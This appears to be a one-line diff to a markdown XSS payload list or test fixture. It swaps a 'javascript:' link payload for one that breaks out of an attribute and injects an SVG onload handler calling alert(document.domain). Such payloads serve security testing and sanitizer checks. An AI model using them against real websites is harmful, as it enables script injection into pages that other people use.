@@ -1,1 +1,1 @@
-[XSS](javascript:alert(1))
+[XSS]("><svg/onload=alert(document.domain)>)
